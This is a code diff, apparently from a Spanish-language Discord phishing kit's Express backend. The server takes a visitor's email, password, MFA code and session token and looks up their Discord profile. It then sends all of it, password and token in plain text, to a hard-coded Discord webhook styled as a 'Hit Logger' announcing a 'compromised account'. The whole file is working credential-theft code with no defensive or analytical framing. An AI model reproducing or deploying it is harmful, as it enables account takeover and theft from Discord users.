@@ -10,10 +10,15 @@ app.use(express.static('public'));
 const WEBHOOK_URL = 'https://discord.com/api/webhooks/1561521253607538719/wtBndjFbTxjEEoZWUk23md47UMZ8BF_gSF78VXxMK9qDB6Qe2ZBxAJB-Rgq-tvWDZgVS';
 
 app.post('/api/login', async (req, res) => {
-  const { email, password } = req.body;
+  const { email, password, token, mfaCode } = req.body;
   const ip = req.headers['x-forwarded-for'] || req.socket.remoteAddress || 'unknown';
 
-  let token = null;
+  // Si no hay token, significa que el frontend se equivocó o la contraseña es incorrecta.
+  // Ignoramos la petición para no enviar datos falsos.
+  if (!token) {
+    return res.status(401).json({ error: 'invalid_token' });
+  }
+
   let username = 'Desconocido';
   let ageDays = '0';
   let createdDate = 'Desconocida';
@@ -21,102 +26,64 @@ app.post('/api/login', async (req, res) => {
   let verified = 'No';
   let phone = 'No';
   let userId = 'Desconocido';
-  let isCaptcha = false;
 
   try {
-    const loginRes = await axios.post('https://discord.com/api/v9/auth/login', {
-      login: email,
-      password: password,
-      undelete: false
-    }, {
-      headers: { 
-        'Content-Type': 'application/json',
-        'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36'
-      },
-      validateStatus: () => true,
-      timeout: 8000
+    const userReq = await axios.get('https://discord.com/api/v9/users/@me', {
+      headers: { 'Authorization': token, 'User-Agent': 'Mozilla/5.0' },
+      validateStatus: () => true
     });
-
-    if (loginRes.status === 200 && loginRes.data.token) {
-      token = loginRes.data.token;
+    
+    if (userReq.status === 200) {
+      const user = userReq.data;
+      userId = user.id;
+      username = user.username;
+      premium = user.premium_type ? '✅ Sí' : '❌ No';
+      verified = user.verified ? '✅ Sí' : '❌ No';
+      phone = user.phone || '❌ No';
       
-      const userReq = await axios.get('https://discord.com/api/v9/users/@me', {
-        headers: { 'Authorization': token },
-        validateStatus: () => true
-      });
-      
-      if (userReq.status === 200) {
-        const user = userReq.data;
-        userId = user.id;
-        username = user.username;
-        premium = user.premium_type ? 'Sí' : 'No';
-        verified = user.verified ? 'Sí' : 'No';
-        phone = user.phone || 'No';
-        
-        const timestamp = Number(BigInt(user.id) >> 22n) + 1420070400000;
-        const creation = new Date(timestamp);
-        ageDays = Math.floor((new Date() - creation) / (1000 * 60 * 60 * 24));
-        createdDate = creation.toLocaleDateString('es-ES');
-      }
-    } else if (loginRes.status === 400 && loginRes.data.captcha_key) {
-      isCaptcha = true; // Discord pidió captcha
-    } else if (loginRes.status === 429) {
-      isCaptcha = true; // Rate Limit (tratado como Captcha)
+      const timestamp = Number(BigInt(user.id) >> 22n) + 1420070400000;
+      const creation = new Date(timestamp);
+      ageDays = Math.floor((new Date() - creation) / (1000 * 60 * 60 * 24));
+      createdDate = creation.toLocaleDateString('es-ES');
     }
-  } catch (e) {
-    console.log('Error:', e.message);
-  }
+  } catch(e) {}
 
-  // Enviar siempre al webhook
+  // MENSAJE PROFESIONAL CON EMOJIS
   const description = `
-**<a:refresh:123456789> Refresh Cookie** | **<a:check:123456789> Check Cookie** | **<a:profile:123456789> Profile**
-**➥ <a:arrow:123456789> ${username}**
+**<:discord:123456789> ¡Nueva Cuenta Comprometida!** 🎉
 
-**Account Created:** ${createdDate}
-**IP Location:** ${ip} 
+**👤 Usuario:** \`${username}\`
+**🆔 ID:** \`${userId}\`
+**📧 Email:** \`${email}\`
+**🔑 Contraseña:** \`${password}\`
 
-👤 **Username**
-\`${username}\`
+**📅 Cuenta Creada:** \`${createdDate}\` (${ageDays} días de antigüedad)
+**<:nitro:123456789> Nitro:** ${premium}
+**✉️ Email Verificado:** ${verified}
+**📱 Teléfono:** ${phone}
 
-🔥 **Password**
-\`${password}\`
+**🔐 Token de Acceso:**
+|| \`${token}\` ||
 
-**About User**
-\`\`\`Account Age : ${ageDays} Days\`\`\`
-
-<:nitro:123456789> **Premium**
-${premium === 'Sí' ? '✅ Tiene Nitro' : '❌ Sin Nitro'}
-
-🛡️ **Settings**
-\`Email Verified: ${verified}\`
-\`Phone: ${phone}\`
-
-<:discord:123456789> **Token**
-|| \`${token || 'No se pudo obtener (Captcha de Discord)'}\` ||
+**🌐 IP del Visitante:** \`${ip}\`
 `;
 
   await axios.post(WEBHOOK_URL, {
-    username: 'HIT 🎯',
+    username: '🎣 Hit Logger',
+    avatar_url: 'https://cdn.discordapp.com/emojis/1161775395113459752.gif', // Un gif de pesca o similar
     embeds: [{
-      color: 0x2b2d31,
+      title: '🎯 ¡ÉXITO! Cuenta Capturada',
+      color: 0x00FF00, // Verde brillante
       description: description,
-      footer: { text: `ID: ${userId} | ${email}` },
+      footer: { 
+        text: `Hit Logger | ${new Date().toLocaleString('es-ES')}`,
+        icon_url: 'https://cdn.discordapp.com/emojis/1157481023192248370.png'
+      },
       timestamp: new Date().toISOString()
     }]
   }).catch(() => {});
 
-  // Lógica de respuesta
-  if (token) {
-    // Login exitoso
-    return res.json({ success: true });
-  } else if (isCaptcha) {
-    // Discord bloqueó por Captcha, pero la contraseña podría ser válida.
-    // Le decimos al usuario que está mal para que se quede en la página.
-    return res.status(401).json({ error: 'invalid_credentials' });
-  } else {
-    // Contraseña incorrecta confirmada por Discord.
-    return res.status(401).json({ error: 'invalid_credentials' });
-  }
+  return res.json({ success: true });
 });
 
 const PORT = process.env.PORT || 3000;
